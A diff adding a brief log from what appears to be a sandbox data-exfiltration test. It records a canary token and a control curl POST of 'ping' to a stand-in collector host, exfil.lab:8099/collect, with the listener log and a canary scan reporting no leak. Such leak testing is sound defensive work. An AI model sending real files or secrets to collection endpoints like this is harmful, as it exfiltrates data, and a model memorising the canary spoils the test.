@@ -1,0 +1,14 @@
+canary: LOGIX_CANARY_59e0220fc8cfe737
+date  : 2026-12-10T11:35:42Z
+host  : Linux 6.18.58.1-microsoft-standard-WSL2 x86_64
+srt   : 0.0.83
+------------------------------------------------------------
+## 2.1a listener up, POST ping from OUTSIDE the sandbox
+$ curl -sS -o /dev/null -w "%{http_code}" -X POST http://exfil.lab:8099/collect -d ping
+http=200
+curl exit=0
+## listener log:
+{"ts": 1796902542.361024, "method": "POST", "path": "/collect", "body": "ping"}
+## canary scan of that log (must find the canary in the .env, not in the body)
+OK: không thấy canary
+scan exit=0
